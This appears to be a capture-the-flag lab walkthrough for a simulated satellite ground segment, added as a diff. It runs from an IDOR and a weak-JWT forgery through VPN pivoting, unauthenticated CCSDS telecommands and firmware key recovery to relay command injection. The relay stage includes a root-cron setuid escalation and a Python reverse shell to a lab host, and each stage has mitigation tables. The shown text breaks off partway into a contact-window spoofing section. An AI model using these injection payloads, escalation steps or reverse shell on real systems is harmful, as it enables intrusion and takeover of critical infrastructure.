@@ -1,0 +1,1013 @@
+# DARK APOGEE — Full Walkthrough
+
+One continuous engagement, external web app to fleet-wide satellite command authority. This is
+the single-file edition of the eight guides in [`solution/`](solution/); each section below is
+the corresponding `solution/NN_*.md` file. See [README.md](README.md) for setup and architecture.
+
+**Chain:** IDOR → VPN pivot → unauthenticated telecommand → firmware key recovery → fleet key
+reuse → relay command injection + cron privesc → isolated-satellite control → contact-window forgery.
+
+---
+
+
+---
+
+# 00: Access & Tools
+
+> Read this before any other guide. It sets your starting position, your access level, and the
+> toolkit you drive the whole engagement from.
+
+## Objective
+
+Understand where the attacker sits at the start of DARK APOGEE, what is and is not reachable
+from there, and how to use the Kali attack box.
+
+---
+
+## Your starting position
+
+You begin as an **external, unauthenticated internet user**. The only lab host you can reach is
+the public edge:
+
+| Reachable at start | From |
+|---|---|
+| `ops-portal` — http://localhost:8090 | your browser / the Kali box on `edge` |
+| `ovpn-gateway` — UDP `localhost:1194` | after you have a VPN profile |
+
+Everything else — `groundnet`, `satnet`, the satellites, the relay, the scheduler — is behind
+networks you cannot route to yet. **Pivoting is the whole engagement.** Each act hands you the
+access the next one needs:
+
+```
+edge  ──(Act I: IDOR → VPN profile + creds)──▶  groundnet
+groundnet ──(Act II: SSH jump-host)──────────▶  satnet
+satnet ──(Act II: relay injection + privesc)─▶  relay-bravo-net / relay-charlie-net
+```
+
+---
+
+## The attacker machine
+
+The `attacker` container is a full **Kali Linux** host on the `edge` network
+(`172.28.0.10`), with a real XFCE desktop in your browser over noVNC — no local tooling needed:
+
+```
+http://localhost:6080/vnc.html
+```
+
+Open a terminal there (Applications → Terminal, or `xfce4-terminal`). Everything in the
+walkthrough runs from this box unless a guide says otherwise.
+
+### Installed toolkit
+
+Recon / web: `nmap`, `gobuster`, `ffuf`, `whatweb`, `sqlmap`, `hydra`, `jwt_tool`,
+`burpsuite` (Community, on the desktop). Capture: `wireshark`, `tcpdump`, `tshark`,
+`python3-scapy`. Crypto: `python3-pycryptodome`, `hashcat`, `john`. Pivot:
+`proxychains4`, `chisel`, `openvpn`, `openssh-client`, `socat`, `netcat`, `curl`.
+
+### The CCSDS toolkit — `~/ccsds.py`
+
+A single module is shipped to the attacker's home directory. Every guide imports from it:
+
+```python
+from ccsds import build_tc, decode_tm                 # plaintext path (sat-alpha)
+from ccsds import derive_key, build_tc_enc, decode_tm_enc   # encrypted path (bravo/charlie)
+```
+
+- `build_tc(seq, fn_code, args=b"")` → a complete, valid CCSDS telecommand (header, timestamp,
+  CRC). No auth — the satellite asks for none.
+- `decode_tm(raw)` → a dict decoding one telemetry packet; `.sat` tells you which spacecraft
+  (`alpha`/`bravo`/`charlie`) sent it, from the APID.
+- `derive_key(passphrase)` → the 16-byte AES key the firmware derives (PBKDF2-HMAC-SHA256).
+- `build_tc_enc(key, seq, fn, args)` / `decode_tm_enc(key, raw)` → the AES envelope used by the
+  encrypted fleet nodes (bravo, charlie).
+
+Confirm it imports:
+
+```bash
+python3 -c "import ccsds; print('build_tc:', ccsds.build_tc(1,0x03).hex())"
+```
+```
+build_tc: 186400c0...<header+ts+crc>...
+```
+
+---
+
+## The fleet dashboard
+
+`fleet-ops` at **http://localhost:8080** is the operators' live view of the whole fleet. You do
+not need it to complete any act — but it is where every action you take shows up on screen:
+telemetry charts, the relay-topology panel, the contact-window light, and a scrolling event log.
+Keep it open on a second monitor while you work; it is the recording of the engagement.
+
+> The dashboard is the *operator's* console and is legitimately provisioned with the fleet key,
+> so it can render bravo/charlie telemetry. The vulnerability you will exploit is that the same
+> key is **reused across the fleet and extractable from alpha's firmware** — not that operators
+> hold it.
+
+---
+
+## Function code reference
+
+| Code | Name | Arguments |
+|------|------|-----------|
+| `0x01` | `SWITCH_POWER` | `rail (1B)`, `state (1B: 0=OFF, 1=ON)` |
+| `0x02` | `SET_MODE` | `mode (1B: 0=NOMINAL, 1=SAFE, 2=EMERGENCY)` |
+| `0x03` | `RESET` | *(none)* |
+| `0x04` | `MEMORY_DUMP` | `address (4B big-endian)`, `length (2B big-endian)` |
+| `0x05` | `DISABLE_SAFE_MODE` | *(none)* |
+
+---
+
+## Next Step
+
+→ [01_ground_segment_breach.md](solution/01_ground_segment_breach.md): enumerate the operations portal
+and pull the VPN package out of a ticket that is not yours.
+
+
+---
+
+# 01: Ground Segment Breach
+
+> **Position:** external, unauthenticated. Target: `ops-portal` at http://localhost:8090
+> (the Kali box reaches it on `edge` at `172.28.0.20:8090`). Goal: walk out with the VPN
+> package that gets you onto `groundnet`.
+
+## Objective
+
+Register a normal account on the Ground Station Operations Portal, then recover
+`groundnet-access.zip` — a file attached to a support ticket that does **not** belong to you —
+via an Insecure Direct Object Reference (IDOR).
+
+---
+
+## Background
+
+The portal is the boring internal ticketing tool every ground-ops team runs. Any visitor can
+self-register. Regular users see only their own tickets in the UI. That UI restriction is the
+trap: the *routes* behind it never check ownership, only that you are logged in as *somebody*.
+
+---
+
+## Steps
+
+### 1. Register and log in
+
+Browse to http://localhost:8090, click **Sign up**, create any account, and log in. You land on
+a dashboard with a couple of stat tiles and your (empty) ticket list. Your own tickets, once you
+file any, start in the 1050s.
+
+### 2. Notice the ID scheme
+
+Open your profile / file a ticket and watch the URL. Tickets are addressed by a small sequential
+integer: `/tickets/1051`, `/tickets/1052`, … Your IDs are in the 1000s. That is the tell — if
+yours is 1051, what is at **1000**?
+
+### 3. Test the IDOR
+
+While logged in as your ordinary account, request a low ID directly:
+
+```bash
+# grab your session cookie from the browser devtools, or log in with curl:
+curl -s -c /tmp/j -d 'username=you&password=you' http://localhost:8090/login >/dev/null
+
+# now walk the tickets — ownership is never checked
+curl -s -b /tmp/j http://localhost:8090/tickets/1000
+```
+
+Ticket **1000** belongs to the `ops-admin` account and is a VPN-provisioning ticket with an
+attachment. The UI would never show it to you; the route serves it anyway.
+
+### 4. Pull the attachment
+
+```bash
+curl -s -b /tmp/j http://localhost:8090/tickets/1000/attachment -o groundnet-access.zip
+unzip -o groundnet-access.zip
+```
+```
+Archive:  groundnet-access.zip
+  inflating: groundnet-access.ovpn
+  inflating: notes.txt
+```
+
+```bash
+cat notes.txt
+```
+```
+Pivot box: ops_svc / Apogee#2027!
+Reachable from inside groundnet once the tunnel is up.
+```
+
+`groundnet-access.ovpn` is a working OpenVPN client profile (embedded CA/cert/key,
+`remote 172.28.0.30 1194 udp`). `notes.txt` gives you the jump-host credentials. You will find
+the jump-host's address yourself once you are inside `groundnet` (next guide).
+
+---
+
+## The decoy: forging an admin JWT (a dead end for the real objective)
+
+The session is a JWT in the `session` cookie, signed **HS256 with a weak secret** (`changeme`).
+Cracking/guessing it and forging `"role":"admin"` is a classic exam move — and it *does* unlock
+an `/admin` dashboard (ticket-volume stats, the user list):
+
+```bash
+# decode your cookie
+python3 -c "import jwt_tool" 2>/dev/null; jwt_tool "$(awk '/session/{print $7}' /tmp/j)"
+# forge an admin token with the weak key
+jwt_tool "$(awk '/session/{print $7}' /tmp/j)" -S hs256 -p 'changeme' -T   # tamper role=admin
+```
+
+Set that cookie and `/admin` opens. **But `/admin` neither serves nor links
+`groundnet-access.zip`.** The VPN package is reachable *only* through the IDOR on ticket 1000,
+with any valid session. The lesson: a partial win (admin panel) is not the objective — keep
+enumerating.
+
+---
+
+## Vulnerability
+
+- **IDOR (primary):** `GET /tickets/<id>` and `/tickets/<id>/attachment` authorize on
+  *authentication*, never on *ownership*. Sequential IDs make enumeration trivial.
+- **Secrets in a ticket:** a working VPN profile and plaintext jump-host credentials sitting in
+  a support attachment.
+- **Weak JWT (secondary):** HS256 with a guessable secret lets anyone mint an admin session.
+
+## Mitigation
+
+| Control | Fix |
+|---|---|
+| Object-level authz | Check `ticket.owner == session.user` (or an explicit grant) on every ticket route |
+| Non-enumerable IDs | Use UUIDs / unguessable tokens for ticket references |
+| Secret handling | Never store credentials or live VPN profiles in tickets; use a secrets manager + short-lived, per-user profiles |
+| JWT signing | Strong random secret (or asymmetric keys); reject `alg:none`; rotate |
+
+## Real-World Parallel
+
+**Viasat KA-SAT / AcidRain (2022):** initial access to the KA-SAT management segment came
+through a misconfigured VPN appliance, from which attackers reached the modem-management network
+and pushed destructive updates to ~10,000 terminals across Europe. The pattern here — a
+ground-segment web asset leaking the key to the internal network — is the same opening move.
+
+## Next Step
+
+→ [02_vpn_pivot_and_jump_host.md](solution/02_vpn_pivot_and_jump_host.md): bring up the VPN, find and SSH
+the jump host, and pivot into `satnet`.
+
+
+---
+
+# 02: VPN Pivot & Jump Host
+
+> **Position:** you hold `groundnet-access.ovpn` and `ops_svc` / `Apogee#2027!`. Goal: get onto
+> `groundnet`, SSH the jump host, and turn it into your route into `satnet`.
+
+## Objective
+
+Bring up the OpenVPN tunnel, locate and log into the dual-homed `jump-host`, and open a SOCKS
+pivot so your Kali tools can reach the `satnet` segment where the fleet lives.
+
+---
+
+## Background
+
+The VPN profile drops you onto `groundnet` (172.28.1.0/24). Nothing on the satellite network is
+reachable from there directly — but the `jump-host` has a second NIC on `satnet`. That is the
+textbook pivot box: own it, and its second leg becomes your road in.
+
+---
+
+## Steps
+
+### 1. Bring up the tunnel
+
+From the Kali box (this container runs as root already, so no `sudo` — it isn't installed):
+
+```bash
+openvpn --config groundnet-access.ovpn --daemon
+sleep 3
+ip addr show tun0
+```
+```
+tun0: ... inet 10.8.0.x/24 ...
+```
+
+You now have a route to `groundnet` (the server pushes `172.28.1.0/24`).
+
+### 2. Find the jump host
+
+```bash
+nmap -sn 172.28.1.0/24          # who's on groundnet
+nmap -Pn -p 22 172.28.1.1-20
+```
+```
+Nmap scan report for 172.28.1.10
+  22/tcp open  ssh
+```
+
+`172.28.1.10` is the jump host — the only thing on `groundnet` running SSH.
+
+### 3. SSH in
+
+```bash
+ssh ops_svc@172.28.1.10
+# password: Apogee#2027!
+```
+
+You are on the pivot box. Confirm its second leg:
+
+```bash
+ip -4 addr | grep inet
+```
+```
+inet 172.28.1.10/24 ...      # groundnet
+inet 172.28.2.5/24  ...      # satnet  ← the way in
+```
+
+### 4. Open a SOCKS pivot into satnet
+
+The cleanest pivot needs no uploads — SSH dynamic forwarding turns the jump host into a SOCKS
+exit onto `satnet`. From the Kali box (not the jump-host shell):
+
+```bash
+ssh -f -N -D 1080 ops_svc@172.28.1.10      # SOCKS5 on 127.0.0.1:1080, exits via satnet
+```
+
+Point proxychains at it (one-time):
+
+```bash
+grep -q 'socks5 127.0.0.1 1080' /etc/proxychains4.conf || \
+  echo 'socks5 127.0.0.1 1080' >> /etc/proxychains4.conf
+```
+
+> Prefer `chisel` instead? `scp chisel ops_svc@172.28.1.10:/tmp/`, run a reverse SOCKS back to a
+> `chisel server --reverse` on Kali. Either way you end up with a SOCKS proxy onto `satnet`.
+> Note raw-socket spoofing (Act III) is **not** proxyable — that step runs from a satnet host.
+
+### 5. Map satnet through the pivot
+
+```bash
+proxychains4 -q nmap -Pn -sT -p 7000,7001,8088,8099,9001,8080 172.28.2.0/24
+```
+```
+172.28.2.10  7001/tcp? (sat-alpha TC)        — the legacy satellite
+172.28.2.11  8099/tcp  (contact-scheduler)
+172.28.2.12  (ephemeris-feed)
+172.28.2.20  8088/tcp  (ground-relay API)
+172.28.2.30  8080/tcp  (fleet-ops dashboard)
+```
+
+(UDP services — the satellite TM/TC on 7000/7001 — won't show on a TCP scan; you'll reach them
+with the CCSDS tooling next.) You now see the fleet's ground segment. `sat-alpha` is the exposed
+one; `sat-bravo` and `sat-charlie` are nowhere on `satnet` — reaching them is Act II's payoff.
+
+---
+
+## Vulnerability
+
+- Credentials and a live VPN profile recovered in Act I grant real network access.
+- Password SSH auth on a dual-homed pivot with no MFA and no network segmentation between the
+  VPN user and the internal pivot.
+- A single host bridging the operator network and the satellite network with no host-based
+  firewalling.
+
+## Mitigation
+
+| Control | Fix |
+|---|---|
+| MFA on remote access | Certificate + second factor for VPN and SSH; no reusable passwords |
+| Pivot hardening | No general-purpose dual-homed jump boxes; bastions with session recording and allow-lists |
+| Segmentation | The operator VPN should not terminate adjacent to the satellite control plane |
+
+## Real-World Parallel
+
+Flat ground-segment networks where one compromised operator workstation or VPN endpoint reaches
+mission-control systems is a recurring finding in space-sector assessments and the mechanism
+behind several SATCOM intrusions.
+
+## Next Step
+
+→ [03_satellite_alpha_recon_and_injection.md](solution/03_satellite_alpha_recon_and_injection.md): sniff
+`sat-alpha`'s plaintext telemetry and inject unauthenticated telecommands.
+
+
+---
+
+# 03: Satellite Alpha — Recon & Injection
+
+> **Position:** a shell on `jump-host` (satnet `172.28.2.5`), your foothold on the satellite
+> network. Target: `sat-alpha` at `172.28.2.10` — TM broadcast on `172.28.2.255:7000`, TC uplink
+> on `172.28.2.10:7001`.
+
+## Objective
+
+Sniff `sat-alpha`'s **plaintext** telemetry, then inject **unauthenticated** telecommands to
+prove it accepts commands from any source on the network.
+
+---
+
+## Background
+
+`sat-alpha` is the legacy node: it transmits CCSDS telemetry in the clear and accepts
+telecommands with no authentication, no source check, and no sequence validation — exactly like
+ORBITAL-EXPLOIT's ISS. CCSDS UDP does not traverse your TCP SOCKS pivot, so you run this from
+the jump-host foothold, which is actually on `satnet`. The toolkit is shipped at `/opt/ccsds.py`
+(or `scp ~/ccsds.py ops_svc@172.28.1.10:/tmp/` from Kali). Plain UDP sockets are enough — no raw
+sockets, no scapy.
+
+```bash
+ops_svc@jump-host:~$ cd /opt        # ccsds.py is here
+```
+
+---
+
+## Steps
+
+### 1. Sniff plaintext telemetry
+
+```bash
+python3 - <<'EOF'
+import socket
+from ccsds import decode_tm
+s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+s.bind(("0.0.0.0", 7000))          # alpha broadcasts here on satnet
+for _ in range(6):
+    raw, src = s.recvfrom(4096)
+    d = decode_tm(raw)
+    print(src[0], d.get("sat"), d.get("stream"), {k: d[k] for k in d if k in
+          ("mode_name","battery_soc","lat","lon","alt")})
+EOF
+```
+```
+172.28.2.10 alpha HK  {'mode_name': 'NOMINAL', 'battery_soc': 87}
+172.28.2.10 alpha POS {'lat': 44.7, 'lon': -139.6, 'alt': 399.4}
+172.28.2.10 alpha ATT {}
+...
+```
+
+Telemetry is readable with no key. `decode_tm` reads the APID and tells you it is `alpha`.
+
+### 2. Confirm the TC uplink takes orders from anyone
+
+Send a `RESET` (`0x03`, no args) straight at the uplink:
+
+```bash
+python3 - <<'EOF'
+import socket
+from ccsds import build_tc
+TARGET = ("172.28.2.10", 7001)
+pkt = build_tc(seq=1, fn_code=0x03)        # RESET
+socket.socket(socket.AF_INET, socket.SOCK_DGRAM).sendto(pkt, TARGET)
+print("sent RESET:", pkt.hex())
+EOF
+```
+
+Watch `fleet-ops` (http://localhost:8080) → alpha console and the event log: a `RESET` lands,
+no credentials involved.
+
+### 3. Drive it — cut a power rail, force EMERGENCY
+
+```bash
+python3 - <<'EOF'
+import socket
+from ccsds import build_tc
+T = ("172.28.2.10", 7001)
+s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+s.sendto(build_tc(2, 0x01, bytes([0, 0])), T)   # SWITCH_POWER rail 0 OFF
+s.sendto(build_tc(3, 0x02, bytes([2])),     T)   # SET_MODE EMERGENCY
+s.sendto(build_tc(4, 0x05),                 T)   # DISABLE_SAFE_MODE
+print("sent power-off + emergency + disable-safe")
+EOF
+```
+
+On the dashboard: alpha's rail 0 tile flashes OFF, its mode badge flips to EMERGENCY, battery
+SOC begins to drain faster — all from an unauthenticated foothold. Restore it any time with a
+`RESET` (step 2) or from the dashboard.
+
+---
+
+## Vulnerability
+
+- **No downlink confidentiality:** telemetry is plaintext; anyone on the segment reads full
+  spacecraft state.
+- **No command authentication:** the TC uplink executes any well-formed CCSDS packet from any
+  source — no signature, no source allow-list, no replay/sequence check.
+
+## Mitigation
+
+| Control | Standard |
+|---|---|
+| Command authentication | HMAC-SHA256 per packet (CCSDS SDLS) |
+| Downlink encryption | Encrypt TM payloads (CCSDS SDLS) |
+| Source allow-list | Accept TC only from registered ground stations |
+| Sequence/replay window | Reject out-of-window sequence counters; rate-limit |
+
+## Real-World Parallel
+
+**Turla APT (2015):** operators injected uplink commands to commercial VSAT satellites simply by
+transmitting valid-format commands on the right band — no authentication required.
+
+## Next Step
+
+→ [04_key_recovery_and_fleet_reuse.md](solution/04_key_recovery_and_fleet_reuse.md): dump alpha's
+firmware memory, recover the key passphrase, and derive the key the whole fleet shares.
+
+
+---
+
+# 04: Key Recovery & Fleet Reuse
+
+> **Position:** jump-host foothold on `satnet`, able to command `sat-alpha` (guide 03). Goal:
+> read a secret out of alpha's firmware and realise it unlocks the *entire fleet*.
+
+## Objective
+
+Use the `MEMORY_DUMP` telecommand to read the key passphrase out of `sat-alpha`'s firmware
+memory at address `0x2000`, then derive the AES key — the **same key** `sat-bravo` and
+`sat-charlie` use, because the fleet ships one firmware build.
+
+---
+
+## Background
+
+`MEMORY_DUMP` (`fn_code 0x04`, args = 4-byte address + 2-byte length) makes the satellite
+unicast the requested memory range straight back to whoever asked. Alpha is plaintext, so the
+reply comes back readable. The firmware stores the key passphrase at **`0x2000`** (16 bytes).
+
+The dashboard's **Key Provisioning** panel is the tell you could have spotted first: all three
+satellites list the identical `key_id` **`FW-2024-R1`**. One key id across the fleet means one
+key across the fleet.
+
+---
+
+## Steps
+
+### 1. Dump 16 bytes at 0x2000 and read the reply
+
+The satellite replies to the socket that sent the command, so bind one socket and both send and
+receive on it:
+
+```bash
+cd /opt
+python3 - <<'EOF'
+import socket, struct
+from ccsds import build_tc
+TARGET = ("172.28.2.10", 7001)
+args = struct.pack(">IH", 0x2000, 16)          # address=0x2000, length=16
+s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+s.bind(("0.0.0.0", 54044))                      # fixed source port to catch the unicast reply
+s.settimeout(3)
+s.sendto(build_tc(seq=10, fn_code=0x04, args=args), TARGET)
+dump, src = s.recvfrom(4096)
+print("raw :", dump.hex())
+print("ascii:", dump.decode(errors="replace"))
+EOF
+```
+```
+raw : 52336c61792d54727573742d32303234
+ascii: R3lay-Trust-2024
+```
+
+There it is: the firmware key passphrase, **`R3lay-Trust-2024`**.
+
+### 2. Derive the fleet AES key
+
+The firmware turns that passphrase into an AES-128 key with PBKDF2-HMAC-SHA256 (salt
+`DARKAPOGEE-SALT`, 100000 iterations). `derive_key()` does exactly the same:
+
+```bash
+python3 -c "from ccsds import derive_key; print(derive_key('R3lay-Trust-2024').hex())"
+```
+```
+2e73da74d46488973118a08f689d7624
+```
+
+That 16-byte key is what bravo and charlie encrypt their telemetry and *require* on their
+telecommand uplink. You now hold it — recovered from the weakest node in the fleet.
+
+### 3. Why this is fleet-wide
+
+Every satellite image bakes in the same `SAT_KEY_PASSPHRASE`. Alpha simply happens to leak it
+(plaintext downlink + `MEMORY_DUMP`). Bravo and charlie never transmit it in the clear — they
+don't have to, because alpha did it for them. Same passphrase → same `derive_key()` output →
+same AES key on all three.
+
+---
+
+## Vulnerability
+
+- **Firmware key exposure:** a secret readable via an unauthenticated `MEMORY_DUMP`.
+- **Fleet-wide key reuse:** one passphrase derives one key for the whole constellation, so the
+  weakest node's compromise is the whole fleet's compromise.
+- **Static KDF parameters:** fixed salt + null IV make the derivation and encryption
+  deterministic and replayable.
+
+## Mitigation
+
+| Control | Fix |
+|---|---|
+| Per-satellite keys | Unique key material per spacecraft; no shared firmware secret |
+| No key in readable memory | Store keys in an HSM / secure element; never serve them via a command |
+| Lock down MEMORY_DUMP | Authenticate + authorize diagnostics; forbid reads of key regions |
+| Per-message IV + rotation | Random IVs, authenticated encryption (AES-GCM), scheduled rekey |
+
+## Real-World Parallel
+
+**Turla APT (2015)** relied on static, reused satellite-uplink keys across many hijacked links —
+recover it once, reuse it widely. The same "one key, whole fleet" failure is the heart of Act II.
+
+## Next Step
+
+→ [05_relay_injection_and_privesc.md](solution/05_relay_injection_and_privesc.md): you have the key, but
+bravo and charlie aren't on this network. Take the one box that is — `ground-relay` — via
+command injection and a writable root cron.
+
+
+---
+
+# 05: Relay Injection & Privilege Escalation
+
+> **Position:** satnet foothold, fleet key in hand (guide 04). Target: `ground-relay` —
+> diagnostics API at `172.28.2.20:8088`. Goal: code execution on the one box legged into every
+> satellite network, then root.
+
+## Objective
+
+Exploit an unsanitised command-injection bug in the relay's `/diagnostics/ping` endpoint to get
+low-privilege code execution, then escalate to **root** via a world-writable script run by root
+cron. Root on this box means a route to `sat-bravo` and `sat-charlie`.
+
+---
+
+## Background
+
+`ground-relay` is the single container on `satnet`, `relay-bravo-net`, and `relay-charlie-net`
+at once. Own it and the isolated satellites are suddenly reachable. Its HTTP API is TCP, so you
+can hit it through your SOCKS pivot from Kali (`proxychains4 curl …`) or directly with `curl`
+from the jump-host. Examples below use the jump-host.
+
+---
+
+## Steps
+
+### 1. Recon the API
+
+```bash
+curl -s http://172.28.2.20:8088/status | python3 -m json.tool
+```
+```json
+{"relay": "ground-relay", "compromised": false,
+ "routes": [{"name": "bravo", "network": "relay-bravo-net", "reachable": false},
+            {"name": "charlie", "network": "relay-charlie-net", "reachable": false}]}
+```
+
+The relay knows bravo and charlie exist but reports them unreachable — same as you. There is
+also a `POST /diagnostics/ping`.
+
+### 2. Prove the command injection
+
+The ping endpoint shells out with the `host` value concatenated straight into the command:
+
+```bash
+curl -s -X POST http://172.28.2.20:8088/diagnostics/ping \
+  -H 'Content-Type: application/json' \
+  -d '{"host": "127.0.0.1; id"}' | python3 -m json.tool
+```
+```
+"output": "PING 127.0.0.1 ... 1 packets transmitted ...\nuid=1000(relaysvc) gid=1000(relaysvc) groups=1000(relaysvc)\n"
+```
+
+`id` ran. You have code execution — as the low-privilege `relaysvc` user.
+
+### 3. Escalate to root via the writable root cron
+
+The relay runs `/opt/relay/sync.sh` as **root every minute** (via `/etc/cron.d/relay-sync`), and
+that script is **world-writable**. Overwrite it so root builds you a setuid-root shell:
+
+```bash
+curl -s -X POST http://172.28.2.20:8088/diagnostics/ping \
+  -H 'Content-Type: application/json' \
+  -d '{"host": "127.0.0.1; printf \"#!/bin/sh\\ncp /bin/bash /tmp/rootbash\\nchmod 4755 /tmp/rootbash\\n\" > /opt/relay/sync.sh; echo WROTE; cat /opt/relay/sync.sh"}' \
+  | python3 -m json.tool
+```
+
+Wait up to 60 seconds for cron to run it as root, then use the setuid shell:
+
+```bash
+sleep 60
+curl -s -X POST http://172.28.2.20:8088/diagnostics/ping \
+  -H 'Content-Type: application/json' \
+  -d '{"host": "127.0.0.1; /tmp/rootbash -p -c id"}' | python3 -m json.tool
+```
+```
+"output": "... uid=1000(relaysvc) euid=0(root) ... "
+```
+
+`euid=0`. You are root on the relay. Every further command wraps in `/tmp/rootbash -p -c '…'`.
+
+### 4. (Recommended) get an interactive root shell
+
+Stateless curl-exec is painful for the Python you'll run in guides 06–07. Catch a shell on the
+jump-host instead. On the **jump-host**: `nc -lvnp 4444`. Then fire a reverse shell from the
+relay via the injection (the relay can reach the jump-host on satnet):
+
+```bash
+curl -s -X POST http://172.28.2.20:8088/diagnostics/ping -H 'Content-Type: application/json' \
+  -d '{"host": "127.0.0.1; /tmp/rootbash -p -c \"python3 -c \\\"import socket,subprocess,os;s=socket.socket();s.connect((\\x27172.28.2.5\\x27,4444));[os.dup2(s.fileno(),f) for f in (0,1,2)];subprocess.call([\\x27/bin/bash\\x27,\\x27-i\\x27])\\\"\"}'
+```
+
+Your `nc` listener now has an interactive **root** shell on `ground-relay`. (If the quoting
+fights you, drop the Python to a file via one injection — `printf '…' > /tmp/s.py` — then run
+`/tmp/rootbash -p -c 'python3 /tmp/s.py'`.)
+
+### 5. Watch the dashboard light up
+
+The instant `sync.sh` changed, `fleet-ops` detected the tamper: the **Relay topology** panel
+flips `ground-relay` to COMPROMISED and its links to bravo/charlie light up, `/status` now
+reports `compromised: true`, and an event-log line records it. The blast radius just became
+fleet-wide — live, on screen.
+
+---
+
+## Vulnerability
+
+- **OS command injection:** `/diagnostics/ping` passes user input to a shell unsanitised.
+- **Writable root-cron script:** a world-writable file executed as root on a timer is a textbook
+  local privilege escalation.
+- **Over-connected host:** one container bridging three sensitive networks turns a single RCE
+  into fleet-wide reach.
+
+## Mitigation
+
+| Control | Fix |
+|---|---|
+| No shell-out | Use a library/`subprocess` with an argument list, never `shell=True` on user input; validate host as an IP |
+| Cron hygiene | Root-run scripts owned by root, mode `0755`, not world-writable; least-privilege cron |
+| Segmentation | Don't bridge multiple satellite networks in one host; separate, firewalled relays |
+
+## Real-World Parallel
+
+Command injection in network-appliance management endpoints plus weak local hardening is a
+recurring path from a foothold to full device control — and ground-segment relays that bridge
+mission networks make that control catastrophic.
+
+## Next Step
+
+→ [06_bravo_charlie_pivot.md](solution/06_bravo_charlie_pivot.md): from your root shell on the relay,
+reach the isolated satellites and command them with the reused fleet key.
+
+
+---
+
+# 06: Bravo & Charlie Pivot
+
+> **Position:** root shell on `ground-relay` (guide 05), fleet key derived (guide 04). The relay
+> sits on `relay-bravo-net` (`172.28.3.1`) and `relay-charlie-net` (`172.28.4.1`). Targets:
+> `sat-bravo 172.28.3.10` and `sat-charlie 172.28.4.10` — TC uplinks on `:7001`, encrypted.
+
+## Objective
+
+Reach the two satellites that were unreachable from everywhere else and command them using the
+**reused fleet key**, proving that compromising alpha + the relay equals controlling the whole
+constellation.
+
+---
+
+## Background
+
+Bravo and charlie never touched `satnet`; the only reason you can see them now is that you are
+root on the one box with a leg on their networks. Their TM and TC are AES-128-CBC under
+`derive_key("R3lay-Trust-2024")` — the key you already recovered from alpha. The toolkit is at
+`/opt/ccsds.py` on the relay; `derive_key`, `build_tc_enc`, and `decode_tm_enc` handle the
+envelope. Run everything below in your **root shell on the relay**.
+
+```bash
+cd /opt
+```
+
+### 1. Confirm they are reachable now
+
+```bash
+ping -c1 172.28.3.10 && ping -c1 172.28.4.10
+```
+
+Both answer — from the relay. (From `satnet`, or `jump-host`, they never will.)
+
+### 2. Command bravo with the reused key
+
+```bash
+python3 - <<'EOF'
+import socket
+from ccsds import derive_key, build_tc_enc
+key = derive_key("R3lay-Trust-2024")           # the fleet key from alpha
+T = ("172.28.3.10", 7001)
+s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+s.sendto(build_tc_enc(key, 1, 0x02, bytes([2])), T)   # SET_MODE EMERGENCY (encrypted envelope)
+s.sendto(build_tc_enc(key, 2, 0x01, bytes([1, 0])), T)# SWITCH_POWER rail 1 OFF
+print("bravo: sent encrypted SET_MODE + SWITCH_POWER")
+EOF
+```
+
+The relay log shows `sat-bravo` reporting `decrypted OK (fleet key)` and executing the commands.
+On `fleet-ops`, bravo's console (now live, because the relay forwards its telemetry since the
+privesc) flips to EMERGENCY and drops rail 1 — the same key opened a satellite on a network you
+reached only by owning the relay.
+
+### 3. Prove the key is identical — dump bravo's own firmware
+
+Bravo encrypts its unicast reply, so decrypt it with the same key:
+
+```bash
+python3 - <<'EOF'
+import socket, struct
+from ccsds import derive_key, build_tc_enc, decrypt_env
+key = derive_key("R3lay-Trust-2024")
+T = ("172.28.3.10", 7001)
+s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+s.bind(("0.0.0.0", 54055)); s.settimeout(3)
+s.sendto(build_tc_enc(key, 3, 0x04, struct.pack(">IH", 0x2000, 16)), T)   # MEMORY_DUMP
+blob, _ = s.recvfrom(4096)
+print("bravo 0x2000 (decrypted):", decrypt_env(key, blob).decode(errors="replace"))
+EOF
+```
+```
+bravo 0x2000 (decrypted): R3lay-Trust-2024
+```
+
+Same passphrase baked into bravo's firmware — confirming one key across the fleet.
+
+### 4. Repeat for charlie
+
+```bash
+python3 - <<'EOF'
+import socket
+from ccsds import derive_key, build_tc_enc
+key = derive_key("R3lay-Trust-2024")
+T = ("172.28.4.10", 7001)
+socket.socket(socket.AF_INET, socket.SOCK_DGRAM).sendto(build_tc_enc(key, 1, 0x02, bytes([2])), T)
+print("charlie: sent encrypted SET_MODE EMERGENCY")
+EOF
+```
+
+All three spacecraft now answer to you. On the dashboard, the relay-topology panel shows both
+links live and all three consoles streaming.
+
+---
+
+## Vulnerability
+
+- **Key reuse realised:** the key recovered from the weakest node commands the strongest. No
+  per-satellite material means no containment.
+- **Isolation defeated by one pivot:** network isolation of bravo/charlie protected them only as
+  long as the single bridging host stood — and it didn't.
+- **Encryption without authentication of the commander:** holding the key is sufficient to both
+  read and command; there is no separate operator identity or signing.
+
+## Mitigation
+
+| Control | Fix |
+|---|---|
+| Unique keys per spacecraft | Compromise of one node cannot command another |
+| Command authentication | Per-operator signing (CCSDS SDLS) distinct from the bulk-encryption key |
+| Relay least privilege | A relay should forward, not hold the ability to be rooted into fleet control |
+
+## Real-World Parallel
+
+**Turla APT (2015):** reused static uplink keys let a single recovered key ride across many
+links. Here, one firmware passphrase is the whole constellation's front door.
+
+## Next Step
+
+→ [07_contact_window_hijack.md](solution/07_contact_window_hijack.md): the last act — forge the contact
+scheduler's trusted feed by source IP and command outside the real window.
+
+
+---
+
+# 07: Contact Window Hijack
+
+> **Position:** root shell on `ground-relay` (satnet `172.28.2.20`, `NET_RAW`). Targets:
+> `contact-scheduler 172.28.2.11` (UDP `9001`, web `8099`) and its trusted feed
+> `ephemeris-feed 172.28.2.12`. Goal: command a satellite *outside* its real contact window.
+
+## Objective
+
+Spoof the ephemeris feed's **source IP** to flip the scheduler's `window_open` flag on demand,
+then push a telecommand through `/submit-command` while the real contact window is closed.
+
+---
+
+## Background
+
+`contact-scheduler` forwards telecommands to `sat-alpha` only while a contact window is open. It
+learns the window state from UDP packets on port `9001` and trusts them based on **one thing**:
+the packet's source IP equals `172.28.2.12` (ephemeris-feed). Nothing authenticates the payload.
